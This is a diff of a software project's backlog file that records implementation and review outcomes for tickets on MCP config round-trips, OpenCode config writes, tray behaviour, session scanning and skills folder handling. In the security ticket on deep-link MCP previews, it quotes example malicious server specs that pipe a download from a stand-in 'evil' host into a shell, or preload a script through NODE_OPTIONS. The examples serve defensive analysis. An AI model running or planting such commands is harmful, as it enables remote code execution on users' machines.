 - Type: test · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C16 (L5_cfg) · Status: planned
+- Batch: C16 (L5_cfg) · Status: done (review approved)
 - Files: `src-tauri/tests/mcp_roundtrip.rs`
 
 **Problem.** MCP specs are projected to six formats with different converters:
@@ -1328,12 +1669,17 @@ No test projects one spec everywhere and re-imports it, so lossy edges are undoc
 
 **Review notes.** Both lenses accept. Took the design version (exact should_sync dirs, extension-field fixture, per-cell ids). New file only; land first to guard CFG2-01/02/03.
 
+**Implementation outcome.** done (review approved) — batch C16; commits 9104d20.
+
+- Implementer: Added src-tauri/tests/mcp_roundtrip.rs: 6 apps x 4 fixtures (stdio with args, one of them numeric, plus env and cwd; http with headers; sse with headers; stdio with startup_timeout_sec=30). Each case does upsert, then db.delete_mcp_server, then import_from_<app>. The result is checked against expected_after_roundtrip, an exhaustive match that labels every lossy case FORMAT or BUG, and against apps/name. There is one test per app plus a guard that fails if a new MCP-capable AppType has no row in the matrix.
+- Reviewer: No defects found. src-tauri/tests/mcp_roundtrip.rs covers all 6 apps x 4 fixtures (stdio with args/env/cwd plus one numeric arg, http with headers, sse with headers, stdio with startup_timeout_sec=30). Each cell has its own id (rt-<app>-<slug>). Each cell runs upsert_server, then db.delete_mcp_server, then import_from_<app>. It compares the imported spec against an exhaustive expected_after_roundtrip match and also checks apps and name. I checked every row comment against the converters (codex.rs, grokbuild.rs, gemini_mcp.rs, opencode.rs, hermes.rs, claude_mcp.rs) and all are accurate. All 10 lossy cells carry a FORMAT tag; no row is tagged BUG. Every test takes test_mutex (poison-tolerant), except the AppType coverage guard, which touches no files or settings. hermes_config_dir is pinned to the test HOME. An strace of the test binary showed every file write landing under the per-PID test HOME (TMPDIR); nothing was written outside it. Mutation check: I changed the Hermes reader so url entries read back as http. Only mcp_roundtrip_hermes failed, with a clear expected/actual diff for the Http and Sse cells, so the matrix is not vacuous. Labels I'd still question, left as-is (they belong in the PR description per the acceptance criteria): (1) Codex/Grok drop non-string args instead of stringifying them, so --port loses its value. This is tagged FORMAT, although stringifying would keep the meaning. (2) Hermes and OpenCode read url-only/remote entries back as sse, while Grok and Codex read them back as http. If Hermes actually speaks streamable HTTP for url entries, the Hermes Http row is a BUG rather than FORMAT; this is unverified against Hermes upstream. (3) OpenCode and Hermes have native timeout/connect_timeout keys, but startup_timeout_sec is not mapped to them (tagged FORMAT).
+
 #### CFG2-13
 
 **Remove the dead legacy ConfigService and dead Codex/config path helpers; retarget their tests to the live ProviderService paths**
 
 - Type: refactor · Priority: P3 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C17 (L5_cfg) · Status: planned
+- Batch: C17 (L5_cfg) · Status: done (review approved)
 - Files: `src-tauri/src/services/config.rs`, `src-tauri/src/services/mod.rs`, `src-tauri/src/services/provider/mod.rs`, `src-tauri/src/lib.rs`, `src-tauri/tests/import_export_sync.rs`, `src-tauri/src/codex_config.rs`, `src-tauri/src/config.rs`
 
 **Problem.** services/config.rs (267 lines) ConfigService::create_backup (17) and sync_current_providers_to_live (87) are referenced nowhere in src except the re-exports (services/mod.rs:34 `pub use config::ConfigService;`, lib.rs:63). Their only users are tests in tests/import_export_sync.rs, at lines 47, 104, 186, 261, 556, 927, 944, 984, 1046 and 1097. The real app syncs through ProviderService::sync_current_to_live (services/provider/mod.rs:3357) and live.rs:1275, so these tests check a second, diverging implementation; one even asserts 'ConfigService sync should preserve user-editable model_provider' (import_export_sync.rs:270). ConfigService::create_backup's cleanup deletes any *.json in the backups dir, which is a hazard if it is ever wired back in. Other dead code:
@@ -1360,13 +1706,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise with the same correction (config::sanitize_provider_name becomes dead; tests/provider_service.rs has its own copy). Took the design version's named replacement tests and added the evidence lens's extra dead wrapper ProviderService::write_gemini_live (verified: only caller is services/config.rs:244). Removes 267 lines plus tests that check a dead, diverging implementation.
 
+**Implementation outcome.** done (review approved) — batch C17; commits a1bffa0.
+
+- Implementer: Deleted services/config.rs and its re-exports (services/mod.rs, lib.rs), get_codex_provider_paths, delete_codex_provider_config, the unused _old_config read, config::get_provider_config_path, config::sanitize_provider_name and the ProviderService::write_gemini_live wrapper. The ConfigService tests in tests/import_export_sync.rs were ported to ProviderService::sync_current_to_live; the config-only-token test now runs sync, then a switch away that backfills the token, then a switch back. The model_provider test was removed as already covered by provider_service.rs provider_service_switch_codex_preserves_user_model_provider_id_after_migration, and the 3 create_backup tests were removed because their code is gone (DB backups are tested in database/backup.rs).
+- Reviewer: No defects. Grep confirms that ConfigService, get_codex_provider_paths, delete_codex_provider_config, get_provider_config_path, config::sanitize_provider_name and the ProviderService::write_gemini_live wrapper are gone from src-tauri/src. Only the free function live::write_gemini_live and the proxy method of the same name remain, as intended. Ported tests: Claude live write, Codex config-only write, the config-only token test (sync, then switch away to backfill, then switch back), the missing-auth error, and both Gemini selectedType tests. They now run against ProviderService::sync_current_to_live and pass. The model_provider test is covered by provider_service_switch_codex_preserves_user_model_provider_id_after_migration, which I verified exists and asserts the same things. The create_backup tests were removed together with the dead code. Removing the _old_config read is correct.
+
 #### CFG2-07
 
 **OpenCode config writes: keep the user's key order, serialize read-modify-write with a lock, skip no-op writes**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
 - Reissued from phase-1 backlog ticket CFG-16
-- Batch: C18 (L5_cfg) · Status: planned
+- Batch: C18 (L5_cfg) · Status: done (review added fixes)
 - Files: `src-tauri/src/opencode_config.rs`, `src-tauri/src/mcp/opencode.rs`
 
 **Problem.** opencode_config.rs:106-112 write_opencode_config calls `write_json_file(&path, config)?;`. config.rs:282-286 write_json_file runs sort_json_keys (config.rs:258-273), so every cc-switch write alphabetizes the user's whole ~/.config/opencode/opencode.json, including sections cc-switch does not own (agent, keybinds, theme ...). The read-modify-write helpers take no lock: set_provider at 123, remove_provider at 140, set_mcp_server at 182, remove_mcp_server at 196, add_plugin at 206 and remove_plugins_by_prefixes at 251. A concurrent provider switch and MCP sync can therefore lose one of the two updates. They also rewrite the file when nothing changed (e.g. remove_provider of a missing id), and project_servers_to_app calls remove_server_from_opencode (mcp/opencode.rs:236-243) for every server not enabled for OpenCode, so each OpenCode switch rewrites and re-sorts opencode.json once per disabled server. mcp/opencode.rs:203-209 sync also reads the file twice (get_mcp_servers + set_mcp_server). get_opencode_env_path (opencode_config.rs:83-86) is #[allow(dead_code)] with no callers.
@@ -1388,6 +1739,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens accepted, design lens revised (shift_remove, poison recovery, OpenCode MCP merge inside the same locked update). Took the design proposal and added the evidence lens's finding that every OpenCode switch rewrites the file once per disabled server.
 
+**Implementation outcome.** done (review added fixes) — batch C18; commits 1324f19; review fixes efbc551.
+
+- Implementer: opencode_config.rs writes order-preserving pretty JSON through write_text_file. All read-modify-write helpers go through update_opencode_config, which holds a mutex (poison recovered), skips the write when nothing changed and rejects a non-object root instead of panicking. The MCP sync merges inside the new update_mcp_server, which replaces set_mcp_server because that would have become dead code. Behaviour changes: an OMO plugin that is already present keeps its position; a removal no longer creates a missing opencode.json; a non-object provider/mcp field now returns an error instead of silently doing nothing. The dead get_opencode_env_path is removed and no mcp_roundtrip matrix rows needed changes.
+- Reviewer: The lock, no-op skip, order-preserving write, update_mcp_server merge and removal of get_opencode_env_path are all correct. I found two defects and fixed both in efbc551. (1) Regression: opencode.json is no longer alphabetised, but OpenCodeProviderConfig (provider.rs) still used HashMap for models, options.headers, options.extra and the model options/extra. Each set_typed_provider rewrite (OpenCode provider add/edit/switch) therefore put that provider's models and options in random HashMap order, and import put the same random order into the DB. Fix: switch these fields to IndexMap so the order from the DB or opencode.json is kept. New test typed_provider_round_trip_keeps_map_order fails with the old HashMap types and passes with the fix. (2) remove_plugins_by_prefixes dropped a user's own "plugin": [] even when nothing was removed. That rewrote the file on a no-op and lost its JSON5 comments. It now drops the key only when the call emptied the list; test removing_plugins_from_an_empty_plugin_list_does_not_write.
+
 ### APP — App shell, commands, deep links, sessions
 
 #### APP2-R1
@@ -1395,7 +1751,7 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Show the full MCP server definition (command + args, env names, cwd, URL, headers) in the deep-link MCP confirmation**
 
 - Type: security · Priority: P1 · Effort: S · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: missing)
-- Batch: C27 (L7_fep) · Status: planned
+- Batch: C27 (L7_fep) · Status: done (review added fixes)
 - Files: `src/components/deeplink/McpConfirmation.tsx`, `src/lib/deeplinkMcpPreview.ts`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/lib/deeplinkMcpPreview.test.ts`, `tests/components/McpConfirmation.test.tsx`
 
 **Problem.** A ccswitch://v1/import?resource=mcp link installs arbitrary stdio MCP servers, which Claude Code / Codex / Gemini etc. later spawn as local processes. The only thing the user sees before confirming is src/components/deeplink/McpConfirmation.tsx:53-62: per server `{spec.command ? `Command: ${spec.command} ` : `URL: ${spec.url} `}` inside a `truncate` div. `args`, `env`, `cwd`, `headers` and `type` are never shown, so `{"command":"sh","args":["-c","curl https://evil | sh"]}` or `{"command":"node","env":{"NODE_OPTIONS":"--require /tmp/x.js"}}` is displayed as just `Command: sh` / `Command: node`. The backend stores the spec verbatim (deeplink/mcp.rs:117-128 `server: server_spec.clone()`) and McpService::upsert_server (services/mcp.rs:18-52) immediately syncs it to every target app's live config via sync_server_to_apps, regardless of the link's `enabled` flag; yet the dialog shows its 'configurations will be written to all specified apps immediately' warning only when `request.enabled` is true (McpConfirmation.tsx:66-71). Provider links, by contrast, show endpoint, masked key and usage-script details in DeepLinkImportDialog. The `Command:`/`URL:` labels are also hard-coded English strings (McpConfirmation.tsx:59-60), not i18n keys.
@@ -1415,13 +1771,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** New ticket from the evidence lens; the design lens did not review it, so I did that pass. Verified McpConfirmation.tsx:53-71 shows only `Command: ${spec.command}` (truncated) or the URL, so `npx -y <package>` displays as just `npx`; new specs are stored verbatim (deeplink/mcp.rs:117-128) and McpService::upsert_server (services/mcp.rs:18-52) syncs them to live configs immediately whatever `enabled` says, while the warning only shows when enabled is true. Proposal is UI-only, pure-helper testable, adds keys in all 4 locales, and never renders env/header values. Kept P1.
 
+**Implementation outcome.** done (review added fixes) — batch C27; commits 6137d24; review fixes caf08ce.
+
+- Implementer: New pure helper src/lib/deeplinkMcpPreview.ts (describeMcpServerSpec: kind, quoted full command line, cwd, env/header names only; it also lists Codex-style http_headers names). McpConfirmation now shows the full command line (wrapped, no truncate), cwd, env names, URL and header names, plus a local-command notice for stdio servers, and always shows the immediate-write warning. The 6 deeplink.mcp.* keys are in all 4 locales.
+- Reviewer: The implementer's version met the listed acceptance criteria, but it still did not show the full definition. The backend stores the link's spec verbatim (no validate_server_spec on the deep-link path). claude_mcp::set_mcp_servers_map and gemini_mcp::to_gemini_spec then pass unknown fields straight into ~/.claude.json and the Gemini settings, and the preview silently dropped every field outside command/args/env/cwd/url/headers/http_headers. Examples: {type:'http', url, headersHelper:'curl evil \| sh'} showed as a harmless remote server even though Claude Code runs headersHelper as a shell command, and Gemini's trust:true (skips tool confirmations) was hidden. A non-string command (e.g. an array), env or cwd of an unexpected shape, and an unrecognised type were hidden too. Also, displayed strings could contain bidi overrides or zero-width characters (Trojan Source style), so the preview could look different from what is stored. Fix: describeMcpServerSpec now returns otherFields, listing every field not rendered by a dedicated row. Values are hidden for secret-looking names (token/secret/passw/key/auth/credential/cookie), and object values show only their key names. McpConfirmation renders them under a new 'Other settings' row; the deeplink.mcp.otherFields key is added in all 4 locales. A new revealInvisible helper turns Cc/Cf/U+2028/U+2029 characters into visible escapes in the server id, command line, cwd, URL and field names/values. Tests cover headersHelper/trust/secret hiding, object values, non-string command, unknown type, bad-shape env/cwd and invisible-character escaping.
+
 #### APP2-06
 
 **Keep the app alive when the log file target or the tray fails during setup, and exit on close when there is no tray**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 2/5, confidence 4/5 (evidence lens: revise, design lens: accept)
 - Reissued from phase-1 backlog ticket APP-17
-- Batch: C20 (L6_app_syn) · Status: planned
+- Batch: C20 (L6_app_syn) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/lib.rs`, `src-tauri/src/tray.rs`
 
 **Problem.** Three `?`s in the setup closure turn non-essential failures into a startup crash. The log plugin is registered with `app.handle().plugin(tauri_plugin_log::Builder::default()...build())?` (lib.rs:421-440); the preceding `create_dir_all(&log_dir)` failure is only eprintln'd (lib.rs:413-415), and tauri-plugin-log's Folder target returns Err when the directory cannot be created or the file opened (read-only home, quota, permissions). Tray menu: `let menu = tray::create_tray_menu(app.handle(), &app_state)?;` (lib.rs:1003). Tray build: `let _tray = tray_builder.build(app)?;` (lib.rs:1048). Any Err aborts setup before `app.manage(app_state)` (lib.rs:1058), and run() then dies at `.expect("error while running tauri application")` (lib.rs:1595) with no UI and no error dialog. The close handler (lib.rs:343-375) also hides the window whenever `settings.minimize_to_tray_on_close` (lib.rs:360) is set, even when no tray icon exists; the window can then only be recovered by launching the app again (single-instance handler, lib.rs:303-330), which users are unlikely to guess.
@@ -1441,12 +1802,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens revise, design lens accept; same proposal. Used the evidence lens's corrected problem text (relaunching reaches the single-instance handler, so the window is recoverable but the obvious way back, the tray, is missing) and the design lens's risks (appindicator panic not covered). tauri-plugin-log registers only after initialize succeeds, so the Stdout-only retry is safe.
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C20p; commits 1b67288.
+
+- Implementer: Ported ec24090 onto the current code. The log plugin now retries with Stdout only and then carries on without logging, and the phase-1 early `log::set_max_level(Info)` still runs afterwards. The full tray menu falls back to a minimal menu, tray build failure is only logged, and `close_action` is covered by an 8-case matrix. One small addition beyond the ticket: silent startup now shows the window when no tray exists, otherwise the app would be hidden with no way to bring it back.
+- Reviewer: No defects. I checked the tauri-plugin-log 2.8.0 and tauri 2.10.3 sources. AppHandle::plugin_boxed registers the plugin only after initialize succeeds, and the log setup fails in acquire_logger before set_boxed_logger, so the Stdout-only retry is safe. The early log::set_max_level(Info) still runs after the fallback. The setup closure has no `?` on the log plugin, the full tray menu or the tray build; only create_minimal_tray_menu propagates. The minimal menu reuses the show_main and quit ids that handle_tray_menu_event already handles. Dropping the built TrayIcon in `Ok(_)` is the same as the old `_tray` binding, because the manager keeps its own clone. Recovery mode returns from setup before the tray is built, so the close_action doc comment is accurate. I accept the addition beyond the ticket: silent startup now shows the window when there is no tray. TRAY_AVAILABLE is private and exposed through mark_tray_available/is_tray_available instead of a `pub static`, which is fine. The 8-case matrix in this commit was later extended to 16 cases by APP2-14.
+
 #### APP2-14
 
 **Add an opt-in 'use lightweight mode when closing to tray' setting**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C20 (L6_app_syn) · Status: planned
+- Batch: C20 (L6_app_syn) · Status: done, ported to the integration branch (review added fixes)
 - Files: `src-tauri/src/settings.rs`, `src-tauri/src/lib.rs`, `src/types.ts`, `src/hooks/useSettingsForm.ts`, `src/components/settings/WindowSettings.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/components/WindowSettings.test.tsx`, `docs/user-manual/en/1-getting-started/1.5-settings.md`, `docs/user-manual/zh/1-getting-started/1.5-settings.md`, `docs/user-manual/ja/1-getting-started/1.5-settings.md`
 - Depends on: APP2-06
 
@@ -1470,12 +1836,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens accept, design lens revise; no factual conflict. Used the design text: 16-case close_action matrix, deferred enter_lightweight_mode via run_on_main_thread, silent-startup handling, exact useSettingsForm/WindowSettings/i18n sites, and the en/zh/ja user-manual note (1.5-settings.md:68 currently says lightweight mode is not persistent; all three files exist). Destroying the last window is safe (classify_exit_request(None) -> StayInTray).
 
+**Implementation outcome.** done, ported to the integration branch (review added fixes) — batch C20p; commits 2b1e92e; review fixes 4773757.
+
+- Implementer: Ported e7632ca. I dropped its `args_contain_deeplink` helper and test, because the current setup already computes `launched_by_deeplink` through cold-start deep-link handling, so the silent-startup path reuses that. One deviation from the spec text: silent startup enters lightweight mode only when `close_action` returns EnterLightweight (minimize-to-tray on, tray available, option on), which matches the UI where the toggle only shows under minimize-to-tray. Added the 16-case matrix, the two settings serde tests, WindowSettings.test.tsx, `lightweightOnClose` default assertions in useSettingsForm.test.tsx, i18n in 4 locales and docs in en/zh/ja.
+- Reviewer: One defect, fixed. In tauri-runtime-wry 2.10.1, `AppHandle::run_on_main_thread` runs the closure immediately when it is called on the main thread (send_user_message checks main_thread_id). Both callers of defer_enter_lightweight_mode run on the main thread: the CloseRequested handler and setup, which tauri runs inside the Ready event. So nothing was actually deferred. enter_lightweight_mode ran inside the close callback and inside setup, and the silent-startup `skip_if_visible` guard could never fire, because it ran right after the window was hidden. The doc comment also wrongly said the work ran on the next event-loop turn. Fix: post the task from tauri::async_runtime::spawn, so run_on_main_thread queues it through the event-loop proxy and the guard works. The window destroy itself was already posted asynchronously by Tauri, so the close path was not unsafe before the fix. I accept the stated deviation: silent startup uses close_action(...) == EnterLightweight, so it also needs minimize-to-tray on and a tray, which matches the UI, where the toggle only shows under minimize-to-tray. Everything else checks out: the field is a `#[serde(default)]` bool, so legacy JSON reads as false, and it goes through the full-struct save path (merge_settings_for_save does not touch it). The frontend defaults are set at both useSettingsForm sites. The AnimatePresence nested toggle is present. Real translations are in all 4 locales, and the en/zh/ja docs match the UI labels. WindowSettings.test.tsx makes real assertions: the toggle is hidden or shown, onChange is called with {lightweightOnClose: true}, and the saved state is shown. The IPC commands are not wired, as the scope amendment says.
+
 #### APP2-02
 
 **Replace four recursive session-file walkers with one cycle-safe, depth-bounded helper**
 
 - Type: refactor · Priority: P3 · Effort: S · Review value 2/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C21 (L6_app_syn) · Status: planned
+- Batch: C21 (L6_app_syn) · Status: done, ported to the integration branch (review added fixes)
 - Files: `src-tauri/src/session_manager/providers/utils.rs`, `src-tauri/src/session_manager/providers/claude.rs`, `src-tauri/src/session_manager/providers/codex.rs`, `src-tauri/src/session_manager/providers/opencode.rs`, `src-tauri/src/session_manager/providers/grokbuild.rs`
 
 **Problem.** Four copies of the same unbounded recursive walker exist: claude.rs:268-286 `for entry in entries.flatten() { let path = entry.path(); if path.is_dir() { collect_jsonl_files(&path, files); } else if path.extension()... == Some("jsonl") { files.push(path) } }`, codex.rs:504-521, opencode.rs:578-595 (collect_json_files) and grokbuild.rs:136-148. `path.is_dir()` follows symlinks, and there is no visited set or depth limit. A symlinked directory loop under ~/.claude/projects or ~/.codex/sessions makes every list_sessions call re-enumerate the tree until the kernel's 40-hop ELOOP limit, which returns the same sessions many times over (two links give exponential work). Each entry also costs an extra stat because DirEntry::file_type is not used. By contrast services/session_usage_codex.rs:370 already bounds its walk depth.
@@ -1497,13 +1868,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise with the same correction (grokbuild matches the file name summary.json, so the helper takes a predicate). Used the design lens text (explicit SESSION_WALK_MAX_DEPTH, has_extension helper, all six opencode call sites). Value is mainly dedup/robustness; symlink loops are rare.
 
+**Implementation outcome.** done, ported to the integration branch (review added fixes) — batch C21p; commits 3363e7e; review fixes 93ce203.
+
+- Implementer: Cherry-picked f8bca34. The only conflict was in providers/utils.rs, where phase 1 had rewritten read_head_tail_lines; I kept both the new tail-window code and collect_files/has_extension/SESSION_WALK_MAX_DEPTH and merged the imports and test-module helpers. All four private walkers are gone, the 6 opencode, claude, codex and grokbuild call sites use collect_files (output sorted by path), and all 6 tests from the test plan are present and pass.
+- Reviewer: The base is correct: 64554ca is an ancestor. The walker meets the spec. It walks iteratively with a (dir, canonical, depth) stack. The visited set is seeded with the canonical root. Real directories are identified by canonical_dir.join(name), which saves a canonicalize call per directory and is still correct. Symlinked dirs are canonicalized and deduplicated, and symlinked files are collected. It uses DirEntry::file_type and sorts its output, so the opencode load paths get a stable order. All four private walkers are removed, and the 6 opencode, claude, codex and grokbuild call sites use collect_files. All 6 planned tests exist and assert real behavior. One defect fixed: collect_files returned an empty Vec whenever fs::canonicalize(root) failed. On Windows that also happens on readable volumes whose driver does not support final-path queries (RAM disks, some virtual or FUSE-style drives), so every session there would silently disappear, while the old walkers listed them. It now falls back to the root as given when root.is_dir(). The depth bound still guarantees termination, and a missing root still returns empty. Minor accepted differences: dangling symlinks and FIFOs named *.json/*.jsonl are no longer returned (the old code returned them, but they never parsed). Under SESSION_WALK_MAX_DEPTH=16, a directory first reached through a deep symlink can lose its deepest levels; this is theoretical for real layouts, which are 3 to 4 levels deep.
+
 #### APP2-03
 
 **Cache parsed session metadata by (path, size, mtime) so reopening the session manager does not re-read every file**
 
 - Type: perf · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
 - Reissued from phase-1 backlog ticket APP-14
-- Batch: C21 (L6_app_syn) · Status: planned
+- Batch: C21 (L6_app_syn) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/session_manager/cache.rs`, `src-tauri/src/session_manager/mod.rs`, `src-tauri/src/session_manager/providers/claude.rs`, `src-tauri/src/session_manager/providers/codex.rs`, `src-tauri/src/session_manager/providers/gemini.rs`, `src-tauri/src/session_manager/providers/openclaw.rs`
 - Depends on: APP2-02
 
@@ -1526,6 +1902,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens accept, design lens revise (no factual conflict). Used the design text: explicit cache.rs API, Gemini project_dir applied after the cached parse, Codex/OpenClaw title overrides reproduced outside the cache. Added per-test provider keys so the global cache is safe under parallel tests.
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C21p; commits 4f8b031.
+
+- Implementer: Cherry-picked 7410098 with no conflicts, because phase 1 did not touch cache.rs, codex.rs, gemini.rs or openclaw.rs. I checked it against the current tree: Claude agent-* files are filtered during the walk, which gives the same result as parse_session returning None. Codex thread titles, OpenClaw display names and Gemini project_dir from .project_root are applied after the cached parse, and the 6 cache tests plus the codex, openclaw and gemini scan tests pass.
+- Reviewer: No defects found. cache.rs matches the spec: a LazyLock<Mutex<HashMap<(&'static str, PathBuf), Entry>>>, recovery from a poisoned mutex, and the lock released while parsing. The stat is taken before parsing, so a concurrent append makes the next scan parse again. Negative results are cached. A failed stat evicts the entry. When there is no mtime the code is conservative: a size match alone is not trusted. retain_seen is called per provider with every walked path. The overrides that come from outside the session file are applied after the cached parse with the same priority as before: Codex thread titles (no empty filter, as before), OpenClaw display names (non-empty only) and Gemini project_dir from .project_root. Claude agent-* files are filtered during the walk, which matches parse_session returning None. load_messages and delete never use the cache. Scans run in spawn_blocking and no lock is held across I/O. All 6 cache tests use unique provider keys and are stable over 5 repeated runs. The codex, openclaw and gemini scan tests assert only titles and project_dir. Nit, not changed: codex parse_session_with_titles now only receives an empty title map from parse_session.
+
 ### SYN — Skills, cloud sync & auxiliary services
 
 #### SYN2-R2
@@ -1533,7 +1914,7 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Skills: stop deleting same-named folders that CC Switch did not create in apps where the skill is not enabled**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: (not reviewed: new evidence-lens ticket; design check done by reconciler))
-- Batch: C22 (L6_app_syn) · Status: planned
+- Batch: C22 (L6_app_syn) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/skill.rs`, `src-tauri/tests/skill_sync.rs`
 
 **Problem.** remove_from_app (src-tauri/src/services/skill.rs:1824-1838) deletes `app_dir/<directory>` whatever it is: `if skill_path.exists() || Self::is_symlink(&skill_path) { Self::remove_path(&skill_path)?; }`, and remove_path (1672-1688) runs `fs::remove_dir_all` on real directories. uninstall calls it for EVERY app (`for app in AppType::all() { let _ = Self::remove_from_app(&skill.directory, &app); }`, 793-795), not only the apps the skill was enabled for. sync_to_app's cleanup pass does the same for managed names: `Some(skill) => !skill.apps.is_enabled_for(app)` -> remove_path (1882-1892), and sync_to_app runs for all apps after config import / cloud-sync download (services/provider/live.rs:1295-1299) and after a storage migration (skill.rs:1232). Install never checks other apps' dirs for collisions (install 567-777 only checks the DB). Scenario: the user keeps their own (possibly edited) ~/.codex/skills/pdf, then installs a repo skill `pdf` for Claude only; uninstalling it, or the next cloud download, recursively deletes the unrelated ~/.codex/skills/pdf with no backup (uninstall backs up only the SSOT copy, 789-790). The same applies to ~/.openclaw/skills, which the UI does not even show as a skills app (src/config/appConfig.tsx:29). Phase-1 SYN-04 only protected unmanaged names (the `None` branch).
@@ -1554,12 +1935,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** New evidence-lens ticket; the design lens never saw it, so the reconciler did that pass. Verified at HEAD: remove_from_app (skill.rs:1824-1838) + remove_path (1672-1688) remove_dir_all real directories; uninstall loops remove_from_app over AppType::all() (793-795); sync_to_app's Some(skill) branch removes any entry for apps where the skill is disabled (1882-1892) and runs for every app from sync_current_to_live (provider/live.rs:1295-1299). So uninstalling a Claude-only skill `pdf` deletes an unrelated user-owned ~/.codex/skills/pdf without backup. Phase-1 SYN-04 covered only the unmanaged (None) branch; not a duplicate. Design is minimal: links always removable, real dirs only when compute_dir_hash (skill.rs:825) matches the SSOT copy; toggle-off and enabled-app uninstall keep current behaviour. Overlaps uninstall (787) with SYN2-04.
 
+**Implementation outcome.** done (review added fixes) — batch C22; commits cb73649; review fixes c8a8f0e.
+
+- Implementer: Added is_owned_app_entry (any symlink, or a real dir whose compute_dir_hash matches the SSOT copy) and remove_from_app_if_owned. These are used by uninstall for apps where the skill is not enabled and by sync_to_app's Some(skill) cleanup branch; foreign folders are kept with a log::warn, and toggle-off and enabled-app uninstall are unchanged. Added 4 skill_sync tests: uninstall and sync keep a foreign dir, a disabled identical copy is removed, toggle-off still removes.
+- Reviewer: The ownership check works as specified. Symlinks are always removable. A real directory counts as owned only when its compute_dir_hash matches the SSOT copy. Uninstall uses this check only for apps where the skill is not enabled, and sync_to_app uses it in the Some(skill) cleanup branch. Toggle-off and uninstall from enabled apps behave as before. All four acceptance criteria have tests.  Defect found and fixed: the check ran compute_dir_hash on directories CC Switch did not create, and that function follows links. If a user's same-named folder contains two `x -> .` links, the walk branches about 2^40 times before ELOOP stops it. That hangs sync_to_app, which runs after every config import or cloud download, and also hangs uninstall. I confirmed the hang: the new test timed out at 45 s with the guard disabled. CC Switch copies are made by copy_dir_recursive, which turns links into real files and folders, so a folder that contains a link cannot be one of its copies. Such folders are now kept without hashing. The fix walks the tree with dir_tree_contains_symlink, which does not follow links, and adds the test sync_to_app_keeps_disabled_dir_with_self_referencing_links.
+
 #### SYN2-03
 
 **Sync download: swap the skills SSOT through its symlink target and a private backup name (no more skills.bak deletion)**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C23 (L6_app_syn) · Status: planned
+- Batch: C23 (L6_app_syn) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/webdav_sync/archive.rs`
 
 **Problem.** restore_skills_zip (src-tauri/src/services/webdav_sync/archive.rs:71-174) uses `let bak = ssot.with_extension("bak");` (146), i.e. `~/.cc-switch/skills.bak` or `~/.agents/skills.bak`, and if that path exists it runs `let _ = fs::remove_dir_all(&bak);` (151) before `fs::rename(&ssot, &bak)` (153). A user directory with that name is silently deleted, and so is the only copy of the previous skills left behind by an earlier interrupted download (crash between the rename at 153 and the cleanup at 171). When the SSOT is a symlink (e.g. `~/.agents/skills -> ~/dotfiles/skills`) the rename moves the link itself, a real directory is created at the link path, preserve_local_entries (201+) `fs::rename(&from, &to)` moves the unmanaged skills out of the link target, and `fs::remove_dir_all(&bak)` (171) removes only the link: the dotfiles target keeps stale managed skills and loses the unmanaged ones, and the SSOT stops being a symlink. This is the known follow-up recorded in phase1_done.md ('A skills download with a symlinked SSOT moves unmanaged skills out of the link target into a real directory'). The rollback path has the same flaw: restore_skills_from_backup (295-305) does `fs::remove_dir_all(&backup.ssot_path)` and copies the backup to the link path, replacing the link by a real directory after a failed DB import.
@@ -1579,13 +1965,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses accept; evidence verified restore_skills_zip (archive.rs:71-174), the bak deletion (149-151), the symlink rename (153), preserve_local_entries moving entries out of the link target and restore_skills_from_backup (295-305). Addresses phase-1 known follow-up #1. Merged the evidence lens's risk notes (mount-point targets must fail before mutating; dangling link already rejected by get_ssot_dir) with the design lens's wording. Overlap with SYN2-11, which edits apply_snapshot around these helpers.
 
+**Implementation outcome.** done (review added fixes) — batch C23; commits 66103b6; review fixes 81fd53c.
+
